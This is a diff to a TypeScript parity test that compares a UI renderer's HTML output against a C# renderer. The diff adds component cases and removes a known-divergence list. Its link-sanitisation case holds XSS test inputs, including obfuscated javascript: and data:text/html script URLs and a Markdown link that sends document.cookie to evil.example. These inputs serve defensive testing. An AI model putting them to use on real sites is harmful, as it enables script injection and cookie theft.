@@ -25,6 +25,7 @@ import { VisualNodeComponent } from './visual-node-component';
 import { Overlay } from './overlay-nodes';
 import {
   AdaptiveNode,
+  Adjustable,
   Anchored,
   Box,
   BoxStyle,
@@ -50,6 +51,7 @@ import {
   LinearGradient,
   LinearOpacityGradient,
   Link,
+  LiveRegion,
   OpacityMask,
   OpacityStop,
   MergeSemantics,
@@ -79,12 +81,13 @@ import {
   VectorShape,
 } from './vocabulary';
 import { AnimatedBuilder } from './animated-builder-node';
+import { CameraPreview } from './camera-preview-node';
 import { Focus, FocusScope } from './focus-nodes';
 import { Listener } from './listener-node';
 import { RawGestureDetector } from './raw-gesture-detector-node';
 import { Sortable, SortableItem } from './sortable-nodes';
 import { TableViewCell } from './table-nodes';
-import { Color, ColorToken, EdgeInsets, FontFamily, Point, SizeValue, SortAnnouncements, SpaceScale, StyleChannels, TableRange, Transform2D, type AppTheme } from './value-types';
+import { Color, ColorToken, EdgeInsets, FontFamily, Point, SizeValue, SortAnnouncements, SpaceScale, StyleChannels, TableRange, Transform2D, type AppTheme, TypeScale } from './value-types';
 import { Accordion } from './components/Accordion';
 import { AccordionItem } from './components/AccordionItem';
 import { ContextMenu } from './components/ContextMenu';
@@ -117,6 +120,7 @@ import { Menu } from './components/Menu';
 import { MenuItem } from './components/MenuItem';
 import { Dialog } from './components/Dialog';
 import { DialogAction } from './components/DialogAction';
+import { ListDetail } from './components/ListDetail';
 import { ListItem } from './components/ListItem';
 import { List } from './components/List';
 import { ListView } from './components/ListView';
@@ -150,6 +154,7 @@ import { installCulture } from '../utils/culture';
 import { calendarFormat } from './__fixtures__/calendar-format';
 import calendarNames from './calendar-names.fixture.json';
 import { ListTheme, SortableTheme, TableTheme } from './theme-slots';
+import { withPatch } from '../eq';
 
 setPhotonTheme(photonTheme);
 
@@ -167,7 +172,7 @@ const lower = (node: unknown): HtmlNode =>
     textPrimary: photonTheme.textPrimary,
     // The runtime's own measurer, as every page's context carries it: a spreadsheet sizes its row
     // numbers with it (happy-dom has no canvas, so it answers 0 and the column keeps its floor).
-    componentContext: { theme: photonTheme, typeScale: 1, measureText: measurePhotonText },
+    componentContext: { theme: photonTheme, typeScale: TypeScale.none, measureText: measurePhotonText },
   });
 
 /**
@@ -408,8 +413,8 @@ function cases(): Record<string, { node: unknown; presses: number[] }> {
         gradient: new LinearGradient(photonTheme.scrim, new ColorToken(Color.transparent)),
         glow: new RadialGradient(photonTheme.colors('info').base, new ColorToken(Color.transparent), 0.5, 0.5, 200, 120),
         patterns: [
-          new GridPattern(24, photonTheme.border, 2, { area: 'border', clipTo: 'padding', attachment: 'window' }),
-          new DrawingPattern(tileArt, TileLength.fraction(0.25), 40, new ColorToken(Color.fromRgb(0x33, 0x44, 0x55)), {
+          withPatch(new GridPattern(24, photonTheme.border, 2), { area: 'border', clipTo: 'padding', attachment: 'window' }),
+          withPatch(new DrawingPattern(tileArt, TileLength.fraction(0.25), 40, new ColorToken(Color.fromRgb(0x33, 0x44, 0x55))), {
             horizontalRepeat: 'once',
             verticalRepeat: 'spaced',
             anchor: new Point(0.5, 1),
@@ -419,7 +424,7 @@ function cases(): Record<string, { node: unknown; presses: number[] }> {
             attachment: 'window',
             opacity: 0.5,
           }),
-          new ImagePattern('img/a"b.png', undefined, undefined, {
+          withPatch(new ImagePattern('img/a"b.png', undefined, undefined), {
             fit: 'cover',
             horizontalRepeat: 'fitted',
             anchor: new Point(1, 0),
@@ -437,7 +442,7 @@ function cases(): Record<string, { node: unknown; presses: number[] }> {
         patterns: [
           new DrawingPattern(tileArt, 48),
           new DrawingPattern(tileArt, 48, undefined, photonTheme.textMuted),
-          new ImagePattern('img/linen.png', 120, undefined, { darkSource: 'img/linen-dark.png' }),
+          withPatch(new ImagePattern('img/linen.png', 120, undefined), { darkSource: 'img/linen-dark.png' }),
         ],
       }),
     );
@@ -738,6 +743,45 @@ function cases(): Record<string, { node: unknown; presses: number[] }> {
         label: 'Open',
       }),
     ),
+    'pressable-around-a-button-in-view': still(
+      new Pressable(new InView(new Button(VisualNode.fromString('Save')), () => {}), () => {}),
+    ),
+    'pressable-around-a-pressable-around-a-button': still(
+      new Pressable(new Pressable(new Button(VisualNode.fromString('Save')), () => {}), () => {}),
+    ),
+    'pressable-around-a-button-and-a-text': still(
+      new Pressable(
+        column(8, new Button(VisualNode.fromString('Save')), new Text('now', 'bodyM', photonTheme.textPrimary)),
+        () => {},
+      ),
+    ),
+    'pressable-around-a-full-width-button': still(
+      new Pressable(
+        new InView(new Button(VisualNode.fromString('Save'), 'primary', 'medium', null, null, null, { expand: true }), () => {}),
+        () => {},
+      ),
+    ),
+    'pressable-around-a-button-that-fills-in-one-arm': still(
+      new Pressable(
+        new AdaptiveNode(
+          new Button(VisualNode.fromString('Save'), 'primary', 'medium', null, null, null, { expand: true }),
+          new Button(VisualNode.fromString('Save')),
+        ),
+        () => {},
+      ),
+    ),
+    'pressable-around-a-button-in-every-arm': still(
+      new Pressable(
+        new AdaptiveNode(new Button(VisualNode.fromString('Save')), new Button(VisualNode.fromString('Save now'))),
+        () => {},
+      ),
+    ),
+    'pressable-disabled-around-a-button': still(
+      new Pressable(new Button(VisualNode.fromString('Save')), () => {}, { disabled: true }),
+    ),
+    'pressable-around-a-box-around-a-button': still(
+      new Pressable(new Box(new BoxStyle({ padding: EdgeInsets.all(8) }), new Button(VisualNode.fromString('Save'))), () => {}),
+    ),
     'pressable-around-a-yielded-checkbox': still(
       new Pressable(
         new Pressable(new Link('/help', new Icon(IconGlyph.fromIcons('info'))), () => {}, { role: 'checkbox' }),
@@ -756,6 +800,77 @@ function cases(): Record<string, { node: unknown; presses: number[] }> {
         new Pressable(new Link('/help', new Icon(IconGlyph.fromIcons('info'))), () => {}, { disabled: true }),
         () => {},
         { label: 'Open' },
+      ),
+    ),
+    'selected-pressable-around-a-control': still(
+      column(
+        8,
+        new Pressable(new Pressable(new Text('Income'), () => {}), () => {}, { selected: true }),
+        new Pressable(new Pressable(new Text('Income'), () => {}, { role: 'checkbox' }), () => {}, { selected: true }),
+        new Pressable(new Pressable(new Text('Income'), () => {}, { role: 'switch' }), () => {}, { selected: true }),
+        new Pressable(new Pressable(new Link('/help', new Icon(IconGlyph.fromIcons('info'))), () => {}), () => {}, { selected: true }),
+      ),
+    ),
+    'expanded-choices': still(
+      column(
+        8,
+        new Pressable(new Text('Daily'), () => {}, { role: 'radio', expanded: true }),
+        new Pressable(new Text('Lisbon'), () => {}, { role: 'option', expanded: true }),
+        new Pressable(new Pressable(new Text('Lisbon'), () => {}, { role: 'option' }), () => {}, { expanded: true }),
+        new Pressable(new Pressable(new Text('Income'), () => {}, { role: 'checkbox' }), () => {}, { expanded: true }),
+      ),
+    ),
+    'pressable-around-a-host-around-a-control': still(
+      column(
+        8,
+        new Pressable(new Group(new Pressable(new Text('Go'), () => {}), { label: 'Trip' }), () => {}, { label: 'Open', selected: true }),
+        new Pressable(new Group(new Pressable(new Text('Go'), () => {})), () => {}, { label: 'Open' }),
+        new Pressable(new LiveRegion(new Pressable(new Text('Go'), () => {})), () => {}, { label: 'Open' }),
+        new Pressable(new Semantics(new Pressable(new Text('Go'), () => {}), { label: 'Trip' }), () => {}, { label: 'Open' }),
+        new Pressable(new Adjustable(new Pressable(new Text('Go'), () => {}, { role: 'radio' }), () => {}, null, 'radiogroup'), () => {}, { label: 'Open' }),
+      ),
+    ),
+    'pressable-around-a-field': still(
+      column(
+        8,
+        new Pressable(new TextEntry('Lisbon', () => {}), () => {}),
+        new Pressable(
+          new TextEntry('Lisbon', () => {}, null, null, false, false, null, false, null, null, 'text', null, 'bodyL', false, false, 3),
+          () => {},
+        ),
+        new Pressable(new TextInput('Lisbon', () => {}), () => {}),
+      ),
+    ),
+    'texts-with-no-words': still(
+      column(
+        8,
+        new Text(''),
+        new Text('', null, null, 0, null, false, false, null, 0, false, false, [new TextRun('Lisbon'), new TextRun('')]),
+        new Tooltip(new Text('hover'), new Text('')),
+        new MergeSemantics(new Text(''), 1),
+      ),
+    ),
+    'text-with-no-runs': still(new Text('Lisbon', null, null, 0, null, false, false, null, 0, false, false, [])),
+    'names-with-no-words': still(
+      column(
+        8,
+        new Pressable(new Text('Income'), () => {}, { label: '' }),
+        new Pressable(new Pressable(new Link('/help', new Icon(IconGlyph.fromIcons('info'))), () => {}, { label: '' }), () => {}, { label: 'Open' }),
+        new Link('/help', new Text('Help'), { label: '' }),
+        new Icon(IconGlyph.fromIcons('info'), null, null, ''),
+        new Drawing(
+          new VectorDrawing(0, 0, 10, 10, [new VectorShape('M0 0 L10 0 L0 10 Z', VectorPaint.solid({ r: 17, g: 24, b: 39, a: 255 }))]),
+          10, 0, null, '',
+        ),
+        new Drawing(
+          new VectorDrawing(0, 0, 10, 10, [
+            withPatch(new VectorShape('M0 0 L10 0 L0 10 Z', VectorPaint.solid({ r: 17, g: 24, b: 39, a: 255 })),
+              { label: '', onPressed: () => {} }),
+          ]),
+          10, 0, null, '',
+        ),
+        new Overlay(new Text('Saved'), true, ''),
+        new CameraPreview({ id: 'feed' }, 320, 240),
       ),
     ),
     'tooltip-escaped-message': still(
@@ -998,7 +1113,7 @@ function cases(): Record<string, { node: unknown; presses: number[] }> {
     'merge-a-heading-that-is-a-link': still(
       new MergeSemantics(
         new Text('', 'title', photonTheme.textPrimary, 0, null, false, false, null, 0, false, false, [
-          new TextRun('Acme', null, false, { destination: '/home' }),
+          withPatch(new TextRun('Acme', null, false), { destination: '/home' }),
         ]),
         1,
       ),
@@ -1045,7 +1160,7 @@ function cases(): Record<string, { node: unknown; presses: number[] }> {
         new MergeSemantics(
           new Text('', 'title', photonTheme.textPrimary, 0, null, false, false, null, 0, false, false, [
             new TextRun('Welcome to '),
-            new TextRun('Acme', null, false, { destination: '/home' }),
+            withPatch(new TextRun('Acme', null, false), { destination: '/home' }),
           ]),
         ),
         1,
@@ -1056,6 +1171,15 @@ function cases(): Record<string, { node: unknown; presses: number[] }> {
         new IconButton(new Icon(IconGlyph.fromIcons('search')), 'Search'),
         new Text('Help'),
       ]),
+    ),
+    'list-detail-titles': still(
+      new ListDetail(
+        () => new Text('The list'),
+        () => new Text('The message'),
+        null,
+        () => VisualNode.fromString('Inbox'),
+        () => VisualNode.fromString('Message'),
+      ),
     ),
     'bottom-navigation-node-icons': still(
       new BottomNavigation(
@@ -1243,12 +1367,12 @@ function cases(): Record<string, { node: unknown; presses: number[] }> {
         new Link(' JaVa\tScRiPt:alert(1)', new Text('folded', 'bodyM', photonTheme.textPrimary)),
         new Link('mailto:team@example.com', new Text('mail', 'bodyM', photonTheme.textPrimary)),
         new Text('', 'bodyM', photonTheme.textPrimary, 0, null, false, false, null, 0, false, false, [
-            new TextRun('data', null, false, { destination: 'data:text/html,<script>alert(1)</script>' }),
-            new TextRun('vb', null, false, { destination: 'VBSCRIPT:msgbox' }),
-            new TextRun('call', null, false, { destination: 'tel:+351210000000' }),
-            new TextRun('web', null, false, { destination: 'HTTPS://example.com' }),
-            new TextRun('here', null, false, { destination: '#top' }),
-            new TextRun('next', null, false, { destination: 'docs/next?page=2' }),
+            withPatch(new TextRun('data', null, false), { destination: 'data:text/html,<script>alert(1)</script>' }),
+            withPatch(new TextRun('vb', null, false), { destination: 'VBSCRIPT:msgbox' }),
+            withPatch(new TextRun('call', null, false), { destination: 'tel:+351210000000' }),
+            withPatch(new TextRun('web', null, false), { destination: 'HTTPS://example.com' }),
+            withPatch(new TextRun('here', null, false), { destination: '#top' }),
+            withPatch(new TextRun('next', null, false), { destination: 'docs/next?page=2' }),
         ]),
         new Markdown(
           "[click](javascript:location='//evil.example/?'+document.cookie) and [docs](https://example.com/docs)",
@@ -1262,11 +1386,11 @@ function cases(): Record<string, { node: unknown; presses: number[] }> {
         new Link('//cdn.example.com/x', new Text('cdn', 'bodyM', photonTheme.textPrimary)),
         new Text('', 'bodyM', photonTheme.textPrimary, 0, null, false, false, null, 0, false, false, [
             new TextRun('Read the '),
-            new TextRun('terms', null, false, { destination: '/terms' }),
+            withPatch(new TextRun('terms', null, false), { destination: '/terms' }),
             new TextRun(', the '),
-            new TextRun('docs', null, false, { destination: 'https://example.com/docs' }),
+            withPatch(new TextRun('docs', null, false), { destination: 'https://example.com/docs' }),
             new TextRun(' and the '),
-            new TextRun('cdn', null, false, { destination: '//cdn.example.com/x' }),
+            withPatch(new TextRun('cdn', null, false), { destination: '//cdn.example.com/x' }),
         ]),
       ),
     ),
@@ -1326,8 +1450,8 @@ function cases(): Record<string, { node: unknown; presses: number[] }> {
     'drawing-with-input-shapes': still(
       new Drawing(
         new VectorDrawing(0, 0, 100, 100, [
-          new VectorShape('M0 0 L100 0 L0 100 Z', VectorPaint.solid({ r: 17, g: 24, b: 39, a: 255 }), undefined, undefined,
-            undefined, undefined, {
+          withPatch(new VectorShape('M0 0 L100 0 L0 100 Z', VectorPaint.solid({ r: 17, g: 24, b: 39, a: 255 }), undefined, undefined,
+            undefined, undefined), {
               label: 'Porto',
               onPressed: () => {},
               selected: true,
@@ -1338,7 +1462,7 @@ function cases(): Record<string, { node: unknown; presses: number[] }> {
                 opacity: 0.9,
               }),
             }),
-          new VectorShape('M100 0 L100 100 L0 100 Z', VectorPaint.inherit, undefined, undefined, undefined, undefined, {
+          withPatch(new VectorShape('M100 0 L100 100 L0 100 Z', VectorPaint.inherit, undefined, undefined, undefined, undefined), {
             label: 'Matosinhos',
             onPressed: () => {},
           }),
@@ -1516,20 +1640,12 @@ function inLinkLanguage<T>(name: string, lower: () => T): T {
   }
 }
 
-/**
- * A generated ID reduced to its shape. An anchored panel's id is a HASH, and the two sides hash
- * different inputs — safe today only because an open panel never comes from SSR, so the two never
- * meet in one document. Comparing the hashes would fail on a difference the product allows; not
- * comparing them would hide a reference pointing at nothing, which `referencesResolve` checks
- * separately on the un-normalised tree.
- */
+/** An attribute's value as the two sides are compared by it. */
 function normalize(attribute: string, value: string): string {
   // CLASS is compared as a SET: attribute order does not enter the CSS cascade — the stylesheet's
   // does — and the two sides do build the list in a different order. WHICH classes are there is
   // what carries meaning, since each is a hash of a declaration, and that stays pinned.
-  const normalised =
-    attribute === 'class' ? value.split(' ').filter(Boolean).sort().join(' ') : value;
-  return normalised.replace(/eq-panel-[a-z0-9]+/g, 'eq-panel-#');
+  return attribute === 'class' ? value.split(' ').filter(Boolean).sort().join(' ') : value;
 }
 
 /**
@@ -1653,18 +1769,6 @@ function canonical(node: HtmlNode): unknown {
   return result;
 }
 
-/**
- * Cases whose trees do NOT agree yet, each for a reason worth writing down rather than papering
- * over. They still run: the assertion is inverted, so the day a case starts agreeing the suite
- * fails and the entry comes out — the list can only shrink.
- *
- * - `text-input`: the twin gives the empty helper line a text node and C# gives the span no child
- *   at all, so the client's tree has one node the server's HTML does not. That is the shape the
- *   forms work already met once — an empty SSR text the reconciler never filled — and fixing it
- *   is a hydration decision in TextInput, which is someone else's open work right now.
- */
-const KNOWN_DIVERGENCES = new Set(['text-input']);
-
 describe('component parity: the twin lowers to the tree C# lowers to', () => {
   const pinned = fixture as Record<string, unknown>;
   const built = cases();
@@ -1674,8 +1778,7 @@ describe('component parity: the twin lowers to the tree C# lowers to', () => {
   });
 
   for (const [name, { node, presses }] of Object.entries(built)) {
-    const known = KNOWN_DIVERGENCES.has(name);
-    it(`${name} lowers identically${presses.length > 0 ? ' through its presses' : ''}${known ? ' (known divergence)' : ''}`, () => {
+    it(`${name} lowers identically${presses.length > 0 ? ' through its presses' : ''}`, () => {
       const actual = inLinkLanguage(name, () => frames(node, presses));
       // A structural mismatch reads as "expected {…} to deeply equal {…}" and tells you nothing
       // about WHERE. EQ_PARITY_DIFF=1 prints both trees so the differing attribute is visible.
@@ -1684,15 +1787,6 @@ describe('component parity: the twin lowers to the tree C# lowers to', () => {
           `\n=== ${name}\n--- C#\n${JSON.stringify(pinned[name], null, 1)}` +
             `\n--- twin\n${JSON.stringify(actual, null, 1)}`,
         );
-      }
-      if (known) {
-        // Recorded rather than hidden, and the list may only SHRINK: a case in it still runs, so
-        // the day it starts agreeing the test says so and the entry comes out.
-        expect(
-          JSON.stringify(actual),
-          `${name} now AGREES — remove it from KNOWN_DIVERGENCES`,
-        ).not.toEqual(JSON.stringify(pinned[name]));
-        return;
       }
       expect(actual).toEqual(pinned[name]);
     });
